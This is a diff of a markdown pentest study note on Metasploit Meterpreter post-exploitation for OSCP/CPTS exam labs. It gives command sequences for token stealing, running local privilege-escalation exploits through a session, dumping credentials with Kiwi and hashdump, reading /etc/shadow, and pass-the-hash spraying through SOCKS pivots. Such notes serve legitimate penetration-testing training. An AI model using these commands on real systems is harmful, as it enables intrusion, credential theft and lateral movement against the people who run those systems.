@@ -1,8 +1,10 @@
 # Metasploit - Post-Exploitation (Meterpreter)
 
-This file covers everything after a session opens. For pre-exploitation (setup, search, configure, payload selection), see [[11-CHEATSHEETS/metasploit]].
+This file covers everything after a session opens. For pre-exploitation (setup, search, configure, payload selection), see [[metasploit]].
 
-> **New to Meterpreter? The one-paragraph version.** A _plain shell_ (what netcat catches) is just the target's own `cmd.exe`/`bash` piped to you — dumb: OS commands only, no tab-complete, Ctrl+C kills it. **Meterpreter is Metasploit's own agent** running in memory on the target: the same access, but with a big menu of built-in hacking commands the OS shell doesn't have — `getsystem`, `hashdump`, `upload`/`download`, `portfwd`, `migrate`, `search`. Going **plain shell → Meterpreter is an upgrade** (see `shell_to_meterpreter`). From inside Meterpreter you can also drop **down** to the raw OS shell with `shell` — and the Meterpreter commands stop working there (see [Shell Access](https://claude.ai/chat/57b52022-a471-4a10-8d45-06f95402fd9a#shell-access)).
+> **Contents** [[#Meterpreter Implementations]] · [[#First Commands After Landing]] · [[#Situational Awareness]] · [[#File System]] · [[#Process Migration]] · [[#Privilege Escalation]] · [[#Local exploit through an existing session]] · [[#Credential Harvesting]] · [[#Extensions]] · [[#Post-Exploitation Modules]] · [[#Shell Access]] · [[#Pivoting]] · [[#Session Management from Meterpreter]] · [[#Exam Tips (OSCP / CPTS)]]
+
+> **New to Meterpreter? The one-paragraph version.** A _plain shell_ (what netcat catches) is just the target's own `cmd.exe`/`bash` piped to you — dumb: OS commands only, no tab-complete, Ctrl+C kills it. **Meterpreter is Metasploit's own agent** running in memory on the target: the same access, but with a big menu of built-in hacking commands the OS shell doesn't have — `getsystem`, `hashdump`, `upload`/`download`, `portfwd`, `migrate`, `search`. Going **plain shell → Meterpreter is an upgrade** (see `shell_to_meterpreter`). From inside Meterpreter you can also drop **down** to the raw OS shell with `shell` — and the Meterpreter commands stop working there (see [[#Shell Access]]).
 
 ---
 
@@ -122,6 +124,14 @@ migrate -N explorer.exe # migrate by NAME (no need to look up the PID first)
 getuid                  # ALWAYS check after migrating — privileges may have changed
 ```
 
+**`getuid` → `Access is denied`?** Your session sits in a process with no usable token (common after IIS/WebDAV exploits). Borrow one:
+
+```bash
+ps                      # find a process with the User column filled (e.g. NT AUTHORITY\NETWORK SERVICE)
+steal_token <PID>       # take that process's token (or: migrate <PID>)
+getuid                  # now works → then local_exploit_suggester
+```
+
 > **Warning:** Migration is one-way and can drop your privilege level. If you migrate from a SYSTEM process to a user process, you lose SYSTEM. Check `getuid` immediately after.
 
 **Common migration targets:**
@@ -156,6 +166,44 @@ getuid → not SYSTEM
 → getuid again to confirm
 ```
 
+### Local exploit through an existing session
+
+Local exploits (`exploit/*/local/*`, privesc) don't attack an IP. They run **through a session you already have** and open a **new** session as root/SYSTEM. Your old session stays.
+
+```bash
+# ── ATTACKER MACHINE (msfconsole) ─────────────────────────────
+# 1. Park the low-priv session (or Ctrl+Z at the meterpreter prompt)
+background
+sessions                                   # note the Id, e.g. 1
+# 2. Find the module (from local_exploit_suggester, or by name)
+search baron
+use exploit/linux/local/sudo_baron_samedit
+# 3. Point it at the session
+set SESSION 1
+# 4. LHOST is NOT carried over from the first module (unless you used setg)
+set LHOST tun0
+show options                               # check LHOST/LPORT before running
+# 5. Run → new session opens
+run
+# 6. Confirm
+sessions                                   # new Id, e.g. 2
+sessions -i 2
+getuid                                     # or: shell → id
+```
+
+Reading the output:
+
+|You see|Meaning|Do|
+|---|---|---|
+|`Started reverse TCP handler on <public IP>`|LHOST defaulted to the wrong interface, the shell can't come back|`set LHOST tun0`, run again|
+|`incompatible session architecture: x86`|Your first session is x86 Meterpreter on an x64 box|Warning only, often still works. If not: get an x64 session first|
+|`could not be validated ... may be a vulnerable build`|The check couldn't confirm|Still worth a run|
+|`Exploit completed, but no session was created`|Wrong target, wrong LHOST, or patched|Fix LHOST, then `show targets` → `set target <alternative>`|
+|`uid=0(root) gid=33(www-data)`|You are root (uid 0 is what counts)|Grab the flag + screenshot|
+
+> **Port clash:** if LPORT 4444 is still in use by another handler, `set LPORT 4445`.  
+> **OSCP:** the local exploit counts as Metasploit use. Fine on your one Metasploit machine (same box as the initial exploit), not on any other. Manual route for this example → [[linux]] §3.2 Case 4.
+
 > **After `getsystem` succeeds, the whole SESSION is SYSTEM** — it swaps your session token, and every `shell` or process you spawn afterward inherits it. So if a later `whoami /priv` (in a dropped shell) suddenly shows the full ~30-privilege SYSTEM set where it showed only a handful before, that's `getsystem` having worked earlier — not magic. Confirm with `getuid` (at the meterpreter prompt) or `whoami` (in a shell) → `nt authority\system`. Caveat: service accounts (SQL Server / IIS app-pool) can carry a big privilege set _without_ being SYSTEM, so `whoami`/`getuid` is the definitive check, not the length of the privilege list.
 
 ---
@@ -176,16 +224,24 @@ hashdump
 ### Kiwi (Mimikatz) — Cleartext Passwords and More
 
 ```bash
-load kiwi               # load the extension
+# load the extension
+load kiwi               
 
-creds_all               # retrieve ALL credentials from memory
-                        # on older Windows (<8.1), WDigest may return cleartext passwords
+# creds from LSASS MEMORY = only users logged in since boot
+# empty on lab boxes where nobody logged in (normal!)
+ # also empty if x86 meterpreter on x64 → sysinfo, then migrate to a 64-bit SYSTEM process
+# on older Windows (<8.1), WDigest may return cleartext passwords
+creds_all               
 
-lsa_dump_sam            # dump SAM database (like hashdump)
-lsa_dump_secrets        # dump LSA secrets — service account passwords, cached creds
+# SAM from the REGISTRY = hashes of ALL local accounts, logged in or not
+# → works even when creds_all is empty (same data as hashdump)
+lsa_dump_sam 
 
-# Kiwi replaces the older 'load mimikatz' — both commands load Kiwi now
+# LSA secrets — service account passwords, cached domain creds, DPAPI key        
+lsa_dump_secrets        
 ```
+
+> **Reading `lsa_dump_secrets`:** look for `cur/text:` lines. That's a **cleartext** password (e.g. `Secret : aspnet_WP_PASSWORD` → `cur/text: Q5C'181g16D'=F`). Try it for that account and reuse it elsewhere. The `cur/hex` blobs (DPAPI_SYSTEM, NL$KM) you can ignore for the exams.
 
 > `creds_all` is the most valuable Kiwi command — on unpatched systems it retrieves cleartext passwords from WDigest memory. Always run after loading.
 
@@ -197,7 +253,7 @@ cat /etc/passwd
 cat /etc/shadow                      # needs root
 ```
 
-> **What to do with harvested creds:** on a chained lab, dumped hashes/passwords are usually the key to the _next_ box — spray them (plaintext and pass-the-hash) at other hosts through your pivot. See [[06b-PRIVESC-WINDOWS]] (Pass the Hash) and [[08-PIVOTING]] (Credential Reuse).
+> **What to do with harvested creds:** on a chained lab, dumped hashes/passwords are usually the key to the _next_ box — spray them (plaintext and pass-the-hash) at other hosts through your pivot. See [[windows]] (Pass the Hash) and [[pivoting]] (Credential Reuse).
 
 ---
 
@@ -274,7 +330,7 @@ exit            # return to Meterpreter from the shell
 
 ## Pivoting
 
-Once inside a host, route traffic through the session to reach internal networks. (Full treatment, including non-Metasploit tunnels: [[08-PIVOTING]].)
+Once inside a host, route traffic through the session to reach internal networks. (Full treatment, including non-Metasploit tunnels: [[pivoting]].)
 
 ```bash
 # From Meterpreter — add routes to the host's internal subnet(s)
@@ -301,7 +357,7 @@ portfwd list
 portfwd delete -l 8080 -p 80 -r 10.10.10.5
 ```
 
-**Let your EXTERNAL tools (nmap, crackmapexec, evil-winrm, smbclient) reach the internal net.** `autoroute` only serves _Metasploit modules_; everything else needs a SOCKS proxy layered on top of the route:
+**Let your EXTERNAL tools (nmap, nxc, evil-winrm, smbclient) reach the internal net.** `autoroute` only serves _Metasploit modules_; everything else needs a SOCKS proxy layered on top of the route:
 
 ```bash
 use auxiliary/server/socks_proxy
@@ -309,7 +365,7 @@ set SRVHOST 127.0.0.1
 set VERSION 5
 run -j                                   # -j = background job
 # then add to the end of /etc/proxychains4.conf:   socks5 127.0.0.1 1080
-proxychains crackmapexec smb 10.10.10.3 -u Administrator -H <hash>
+proxychains nxc smb 10.10.10.3 -u Administrator -H <hash>
 proxychains nmap -sT -Pn -p 445,3389 10.10.10.3     # -sT + -Pn through SOCKS (see 08)
 proxychains evil-winrm -i 10.10.10.3 -u Administrator -H <hash>
 ```
@@ -328,17 +384,19 @@ sessions -i 1       # switch to (interact with) session 1
 
 ---
 
-## eJPT Tips
+## Exam Tips (OSCP / CPTS)
 
+- **OSCP:** everything in this note (getsystem, hashdump, kiwi, local exploits, post modules, autoroute) is Metasploit use. Only on your one Metasploit machine. Know the manual route: [[windows]], [[linux]], [[pivoting]].
+- **CPTS:** no restrictions, use whatever is fastest. Still note the manual fix/root cause for the report.
 - **`sysinfo` + `getuid` immediately** — first two commands after any session. Tells you what you have before you do anything else.
 - **Meterpreter prompt vs dropped shell** — `getuid`/`getsystem`/`hashdump` work at `meterpreter >`; after `shell` you're in cmd.exe/bash where only OS commands work. Mixing them up is the classic time-waster (`'getuid' is not recognized`).
 - **Check `getuid` after every `migrate`** — migration can silently drop your privilege level.
 - **`getsystem` before `hashdump`** — hashdump needs SYSTEM. Try `getsystem` first, then `migrate` into lsass.exe if that fails. Once getsystem works, every spawned shell inherits SYSTEM.
 - **`load kiwi` + `creds_all`** — often returns cleartext passwords on unpatched Windows systems. Always try it.
-- **`search -f passwords.txt -d C:\Users`** — fast way to find sensitive files without manually browsing the filesystem. `search -f *flag*` for CTF flags.
-- **`local_exploit_suggester`** — saves hours of manual privesc research. Run it whenever you land as a low-privilege user.
+- **`search -f passwords.txt -d C:\Users`** — fast way to find sensitive files without manually browsing the filesystem. `search -f *flag*` for flags (`local.txt` / `proof.txt` on OSCP).
+- **`local_exploit_suggester`** — fast lead list when you land as a low-privilege user. Run the suggested module through your session, and `set LHOST tun0` in every new module (see [[#Local exploit through an existing session]]).
 - **`post/multi/manage/shell_to_meterpreter`** — if you get a basic shell (from a non-Metasploit exploit or netcat), upgrade it to Meterpreter with this module.
 - **Match payload arch** — x64 target/process → `windows/x64/meterpreter/...`. An x86 payload against x64 fails before a session ever opens.
 - **Pivoted target won't call back → use `bind_tcp`** — reverse payloads need the target to reach your Kali; internal hosts usually can't. Bind is the default for anything behind a pivot.
-- **`autoroute` serves MSF modules; add `socks_proxy` + proxychains for external tools** — nmap/cme/evil-winrm don't obey autoroute on their own.
+- **CPTS:** `autoroute` serves MSF modules; add `socks_proxy` + proxychains for external tools — nmap/nxc/evil-winrm don't obey autoroute on their own.
 - **`run` inside Meterpreter** — you can run post modules directly without backgrounding: `run post/windows/gather/enum_domain SESSION=1` (or just `run post/...` and it uses the current session).
